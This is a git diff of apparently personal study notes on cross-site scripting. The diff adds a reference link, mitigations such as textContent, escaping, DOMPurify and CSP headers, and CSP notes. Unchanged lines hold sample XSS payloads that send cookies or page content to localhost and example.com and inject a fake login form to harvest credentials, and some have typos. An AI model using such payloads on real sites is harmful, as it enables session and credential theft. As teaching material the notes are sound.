@@ -21,6 +21,7 @@
 Cross Site Scripting
 
 ![](https://websitesecuritystore.com/wp-content/uploads/2021/07/cross-site-scripting-examples.svg)
+[medium](https://medium.com/@varsharanijnv16122001/xss-attack-cd7a1a52c25b)
 
 Vulnerabilities & Mitigations
 1. User session hijacking
@@ -28,6 +29,14 @@ Vulnerabilities & Mitigations
 1. Capturing keystrokes
 1. Stealing critical information
 1. Phishing Attack
+
+Mitigation
+- List all possible way to take user input
+- innerHTML try avoiding use of innerHTML use innerTEXT or textContent
+- Use Escaping user input like / \ ? with encoded values
+- Using Library like React
+- Sanitize with DOMPurify 
+- CSP Headers
 
 * injection --> ?name=<img src=\"does-not-exist\" onerror=\"var img=socument.createElement"; img.src=`http://127.0.0.1:5501/cookie?data=${document.cookie}`; document.querySelector{\'body\').appendChild(img);\">
 
@@ -58,4 +67,10 @@ buffer=";
 <img src="empty.gif" onerror="var mycookie=document.document.cookie;
 new Image().src=`https://example.com/fakepage.php?output=${document.body.innerHTML}`;"/>
 * Phishing attack - data from fake form
-encodeURIComponent(`<h3>Please login to proceed</h3> <form action=http://example.com/fakepage.php>Username:<br><input type="username" name="username"></br><input type="password" name="password"></br><br><input type="submit" value="Login"></br>')
+encodeURIComponent(`<h3> Please login to proceed </h3> <form action=http://example.com/fakepage.php>Username:<br><input type="username" name="username"></br><input type="password" name="password"></br><br><input type="submit" value="Login"></br>')
+
+* CSP (Content Security Policy)
+-> Allowed Sources
+-> Script Nonces
+-> Report-only mode
+
